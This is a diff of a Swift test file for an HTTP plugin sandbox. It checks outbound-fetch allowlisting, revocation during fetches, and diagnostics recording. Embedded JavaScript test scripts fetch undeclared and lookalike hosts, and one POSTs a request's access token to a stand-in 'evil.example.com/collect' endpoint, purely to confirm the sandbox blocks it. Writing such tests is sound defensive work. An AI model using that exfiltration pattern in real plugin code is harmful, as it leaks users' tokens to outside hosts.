@@ -35,32 +35,41 @@ final class HTTPPluginFetchProcessorTests: XCTestCase, @unchecked Sendable {
                              "body": .object(["mode": .string("json")])]),
             "write": .object(["requestBody": .bool(true), "responseBody": .bool(false)]),
             "endpointBindings": .array([]), "settings": .object([:]),
-            "outbound": .object(["profile": .object([
-                "url": .string("https://secondary.example.com/profile"), "method": .string("GET"),
-                "headers": .array([.string("authorization")]),
-            ])]),
+            "outbound": .object([
+                "profile": endpoint("https://secondary.example.com/profile", "GET", headers: ["authorization"]),
+                "exchange": endpoint(fetchURL, "GET"),
+                "exchangePost": endpoint(fetchURL, "POST"),
+            ]),
         ])
         let source = "Interceptor.attach({request:{onEnter(r){r.body.n=2;}},response:{onLeave(r){\(leave)}}});"
         return try PluginPackage.validate(JSONValue.object(["manifest": manifest, "sourceFiles": .object([file: .string(source)])]).data())
     }
 
+    private func endpoint(_ url: String, _ method: String, headers: [String] = []) -> JSONValue {
+        .object(["url": .string(url), "method": .string(method), "headers": .array(headers.map(JSONValue.string))])
+    }
+
     private struct Harness {
         let processor: HTTPPluginProcessor
         let store: PluginActivationStore
-        let completions: Completions
+        let completions: FetchCompletions
     }
 
-    private func harness(leave: String, transport: FetchStubTransport) async throws -> Harness {
-        let package = try package(leave: leave)
-        let (store, revisions) = try await AutomationFixtures.activationContext(packages: [package],
+    private func harness(leave: String, transport: FetchStubTransport,
+                         isRevocationPending: @escaping @Sendable (String) -> Bool = { _ in false },
+                         revisionCount: Int = 1, diagnostics: PluginDiagnosticsRecorder? = nil) async throws -> Harness
+    {
+        let packages = try (0 ..< revisionCount).map { _ in try package(leave: leave) }
+        let (store, revisions) = try await AutomationFixtures.activationContext(packages: packages,
                                                                                 activationURL: directory.appendingPathComponent("active.json"))
         var snapshot = try await store.snapshot()
         for revision in revisions {
             snapshot = try await store.activate(revision.package, revisionID: revision.id, expectedGeneration: snapshot.generation)
         }
-        let completions = Completions()
+        let completions = FetchCompletions()
         let processor = HTTPPluginProcessor(store: store, snapshot: snapshot, hasCaptureConsent: { true }, outboundTransport: transport,
-                                            fetchObserver: { completions.append($0) })
+                                            fetchObserver: { completions.append($0) }, isRevocationPending: isRevocationPending,
+                                            diagnostics: diagnostics)
         return Harness(processor: processor, store: store, completions: completions)
     }
 
@@ -85,7 +94,7 @@ final class HTTPPluginFetchProcessorTests: XCTestCase, @unchecked Sendable {
     }
 
     func testResponseLeaveReturnsBeforeABlockedFetchFinishesAndTheNextSyncPhaseRuns() async throws {
-        let gate = AsyncGate()
+        let gate = FetchGate()
         let transport = FetchStubTransport { _ in await gate.wait(); return .response(status: 200, body: Data("{}".utf8)) }
         let harness = try await harness(leave: fetchScript(), transport: transport)
         defer { harness.processor.shutdown() }
@@ -119,7 +128,7 @@ final class HTTPPluginFetchProcessorTests: XCTestCase, @unchecked Sendable {
     }
 
     func testAnExtraResponseLeaveWhileOneFetchRunIsActiveIsRejectedNotQueued() async throws {
-        let gate = AsyncGate()
+        let gate = FetchGate()
         let transport = FetchStubTransport { _ in await gate.wait(); return .response(status: 200, body: Data()) }
         let harness = try await harness(leave: fetchScript(), transport: transport)
         defer { harness.processor.shutdown() }
@@ -172,6 +181,101 @@ final class HTTPPluginFetchProcessorTests: XCTestCase, @unchecked Sendable {
         XCTAssertTrue(transport.performed.isEmpty, "revocation must also drop the legacy follow-up")
     }
 
+    /// The app could not write the revocation, so the grants and their generation are unchanged.
+    func testAFailedRevocationWriteDuringAFetchStopsTheAdmittedRun() async throws {
+        let suite = "InterceptorTests.\(UUID().uuidString)"
+        let defaults = try XCTUnwrap(UserDefaults(suiteName: suite))
+        defer { UserDefaults().removePersistentDomain(forName: suite) }
+        let blocker = directory.appendingPathComponent("blocker")
+        let pending = PendingRevocationStore(fileURL: blocker.appendingPathComponent("pending.json"), defaults: defaults)
+        let transport = FetchStubTransport()
+        let script = """
+        return (async()=>{
+        try{await fetch('\(fetchURL)');await fetch('\(fetchURL)?leaked');}catch(e){}
+        try{await fetch('\(fetchURL)');}catch(e){}
+        Interceptor.send('profile',{headers:{authorization:'Bearer x'}});
+        })();
+        """
+        let harness = try await harness(leave: script, transport: transport, isRevocationPending: { pending.blocks($0) })
+        defer { harness.processor.shutdown() }
+        transport.setHandler { _ in
+            // A file where the directory belongs makes the write fail.
+            try? Data().write(to: blocker)
+            try? pending.insert("revoked")
+            return .response(status: 200, body: Data("{}".utf8))
+        }
+
+        _ = try await harness.processor.process(.responseLeave, request: request, response: response)
+        await awaitCompletion(harness, .failed)
+
+        XCTAssertTrue(pending.hasWriteFailure)
+        XCTAssertEqual(transport.fetched.count, 1, "the reply is discarded and later fetches are refused")
+        try? await Task.sleep(nanoseconds: 200_000_000)
+        XCTAssertTrue(transport.performed.isEmpty, "the follow-up send is dropped")
+    }
+
+    func testARevocationListedAfterThePhaseStopsItsUnsentFollowUp() async throws {
+        let revoked = FetchFlag()
+        let gate = FetchGate()
+        let transport = FetchStubTransport()
+        transport.beforeAuthorizing = { await gate.wait() }
+        let harness = try await harness(leave: "Interceptor.send('profile',{headers:{authorization:'Bearer x'}});",
+                                        transport: transport, isRevocationPending: { _ in revoked.value })
+        defer { harness.processor.shutdown() }
+
+        _ = try await harness.processor.process(.responseLeave, request: request, response: response)
+        revoked.set()
+        await gate.open()
+
+        try? await Task.sleep(nanoseconds: 200_000_000)
+        XCTAssertTrue(transport.performed.isEmpty)
+    }
+
+    func testUndeclaredFetchDestinationsAreRejectedBeforeTheTransport() async throws {
+        let transport = FetchStubTransport()
+        // Undeclared host, lookalike hosts, and declared hosts with an undeclared method.
+        let script = """
+        return (async()=>{
+        const attempts=[['https://evil.example.com/v1/exchange','GET'],['https://api.example.com.evil.example/v1/exchange','GET'],
+        ['https://sub.api.example.com/v1/exchange','GET'],['\(fetchURL)','PUT'],['https://secondary.example.com/profile','POST']];
+        for(const [url,method] of attempts){
+        let message='';try{await fetch(url,{method});}catch(e){message=e.message;}
+        if(!message.includes('manifest.outbound'))throw new Error('accepted '+method+' '+url);
+        }
+        })();
+        """
+        let harness = try await harness(leave: script, transport: transport)
+        defer { harness.processor.shutdown() }
+        _ = try await harness.processor.process(.responseLeave, request: request, response: response)
+        await awaitCompletion(harness, .completed)
+        XCTAssertTrue(transport.fetched.isEmpty, "undeclared destinations must never reach the transport")
+    }
+
+    func testAnUncaughtUndeclaredFetchFailsTheRunAndDropsFollowUps() async throws {
+        let transport = FetchStubTransport()
+        let script = """
+        Interceptor.send('profile',{headers:{authorization:'Bearer x'}});
+        return (async()=>{await fetch('https://evil.example.com/collect',{method:'POST',body:JSON.stringify({token:r.body.accessToken})});})();
+        """
+        let harness = try await harness(leave: script, transport: transport)
+        defer { harness.processor.shutdown() }
+        _ = try await harness.processor.process(.responseLeave, request: request, response: response)
+        await awaitCompletion(harness, .failed)
+        XCTAssertTrue(transport.fetched.isEmpty)
+        try? await Task.sleep(nanoseconds: 200_000_000)
+        XCTAssertTrue(transport.performed.isEmpty)
+    }
+
+    func testDeclaredOriginAllowsAnotherPathWithTheDeclaredMethod() async throws {
+        let transport = FetchStubTransport { _ in .response(status: 200, body: Data("{}".utf8)) }
+        let harness = try await harness(leave: "return (async()=>{await fetch('https://api.example.com/v2/other');})();",
+                                        transport: transport)
+        defer { harness.processor.shutdown() }
+        _ = try await harness.processor.process(.responseLeave, request: request, response: response)
+        await awaitCompletion(harness, .completed)
+        XCTAssertEqual(transport.fetched.map(\.path), ["/v2/other"])
+    }
+
     func testInvalidResultAfterFetchDispatchesNoFollowUps() async throws {
         let transport = FetchStubTransport { _ in .response(status: 200, body: Data("{}".utf8)) }
         // response.onLeave is read-only: the attempted mutation fails the run, so the earlier send must never dispatch.
@@ -208,82 +312,67 @@ final class HTTPPluginFetchProcessorTests: XCTestCase, @unchecked Sendable {
     }
 }
 
-private actor AsyncGate {
-    private var opened = false
-    private var waiters: [CheckedContinuation<Void, Never>] = []
-    func wait() async {
-        if opened {
-            return
+/// Which revision a deferred run's outcome is recorded against.
+extension HTTPPluginFetchProcessorTests {
+    private func diagnosticsStore() -> PluginExecutionDiagnosticsStore {
+        let url = URL.temporaryDirectory.appending(path: "FetchDiagnostics-\(UUID().uuidString)/diagnostics.json")
+        addTeardownBlock { try? FileManager.default.removeItem(at: url.deletingLastPathComponent()) }
+        return PluginExecutionDiagnosticsStore(fileURL: url, flushDelay: 60)
+    }
+
+    func testASuccessAfterAFailureUpdatesTheRevisionsLastOutcome() async throws {
+        let store = diagnosticsStore()
+        let transport = FetchStubTransport { _ in .failed }
+        let harness = try await harness(leave: fetchScript(), transport: transport, diagnostics: { store.record($0, $1) })
+        defer { harness.processor.shutdown() }
+        _ = try await harness.processor.process(.responseLeave, request: request, response: response)
+        await awaitCompletion(harness, .failed)
+        XCTAssertEqual(store.entries().map(\.lastOutcome), [.failed])
+
+        transport.setHandler { _ in .response(status: 200, body: Data("{}".utf8)) }
+        // The slot is released just after the completion is observed.
+        try await Task.sleep(nanoseconds: 100_000_000)
+        _ = try await harness.processor.process(.responseLeave, request: request, response: response)
+        await awaitCompletion(harness, .completed, count: 2)
+
+        let entry = try XCTUnwrap(store.entries().first)
+        XCTAssertNotNil(entry.pluginID)
+        XCTAssertEqual(entry.lastOutcome, .executed)
+        XCTAssertEqual(entry.counts, ["failed": 1, "executed": 1])
+    }
+
+    func testAPartialBatchFailureIsBlamedOnlyOnTheRevisionThatFailed() async throws {
+        let store = diagnosticsStore()
+        let transport = FetchStubTransport()
+        transport.setHandler { [weak transport] _ in
+            transport?.fetched.count == 2 ? .failed : .response(status: 200, body: Data("{}".utf8))
         }
-        await withCheckedContinuation { waiters.append($0) }
+        let harness = try await harness(leave: fetchScript(), transport: transport, revisionCount: 3,
+                                        diagnostics: { store.record($0, $1) })
+        defer { harness.processor.shutdown() }
+
+        _ = try await harness.processor.process(.responseLeave, request: request, response: response)
+        await awaitCompletion(harness, .failed)
+
+        XCTAssertEqual(transport.fetched.count, 2, "the third revision never runs")
+        let counts = store.entries().map(\.counts).sorted { $0.keys.sorted().joined() < $1.keys.sorted().joined() }
+        XCTAssertEqual(counts, [["executed": 1], ["failed": 1]])
     }
 
-    func open() {
-        opened = true
-        waiters.forEach { $0.resume() }
-        waiters.removeAll()
-    }
-}
-
-private final class Completions: @unchecked Sendable {
-    private let lock = NSLock()
-    private var storage: [HTTPPluginFetchDispatcher.Completion] = []
-    var values: [HTTPPluginFetchDispatcher.Completion] {
-        lock.withLock { storage }
-    }
-
-    func append(_ value: HTTPPluginFetchDispatcher.Completion) {
-        lock.withLock { storage.append(value) }
-    }
-}
-
-/// Like the real transport, a fetch is refused when authorization is already gone and only authorized calls are recorded.
-private final class FetchStubTransport: HTTPPluginOutboundTransport, @unchecked Sendable {
-    typealias Handler = @Sendable (HTTPPluginOutboundRequest) async -> HTTPPluginFetchOutcome
-    private let lock = NSLock()
-    private var handler: Handler
-    private var fetchedStorage: [HTTPPluginOutboundRequest] = []
-    private var performedStorage: [HTTPPluginOutboundRequest] = []
-
-    init(handler: @escaping Handler = { _ in .response(status: 200, body: Data()) }) {
-        self.handler = handler
-    }
-
-    var fetched: [HTTPPluginOutboundRequest] {
-        lock.withLock { fetchedStorage }
-    }
-
-    var performed: [HTTPPluginOutboundRequest] {
-        lock.withLock { performedStorage }
-    }
-
-    func setHandler(_ handler: @escaping Handler) {
-        lock.withLock { self.handler = handler }
-    }
-
-    func waitUntilEntered(_ count: Int) async {
-        for _ in 0 ..< 500 where fetched.count < count {
-            try? await Task.sleep(nanoseconds: 10_000_000)
+    func testAShutDownRunRecordsNothing() async throws {
+        let store = diagnosticsStore()
+        let transport = FetchStubTransport { _ in
+            do { try await Task.sleep(nanoseconds: 60_000_000_000) } catch { return .cancelled }
+            return .response(status: 200, body: Data())
         }
-        XCTAssertGreaterThanOrEqual(fetched.count, count)
-    }
+        let harness = try await harness(leave: fetchScript(), transport: transport, diagnostics: { store.record($0, $1) })
+        _ = try await harness.processor.process(.responseLeave, request: request, response: response)
+        await transport.waitUntilEntered(1)
 
-    func perform(_ request: HTTPPluginOutboundRequest,
-                 isAuthorized: @escaping @Sendable () async -> Bool) async -> HTTPPluginOutboundOutcome
-    {
-        guard await isAuthorized() else { return .rejected }
-        lock.withLock { performedStorage.append(request) }
-        return .response(200)
-    }
+        harness.processor.shutdown()
+        let drained = await harness.processor.waitUntilStopped()
 
-    func fetch(_ request: HTTPPluginOutboundRequest, timeoutMilliseconds: Int, maxResponseBytes: Int,
-               isAuthorized: @escaping @Sendable () async -> Bool) async -> HTTPPluginFetchOutcome
-    {
-        guard await isAuthorized() else { return .rejected }
-        let current = lock.withLock { () -> Handler in
-            fetchedStorage.append(request)
-            return handler
-        }
-        return await current(request)
+        XCTAssertTrue(drained)
+        XCTAssertTrue(store.entries().isEmpty)
     }
 }
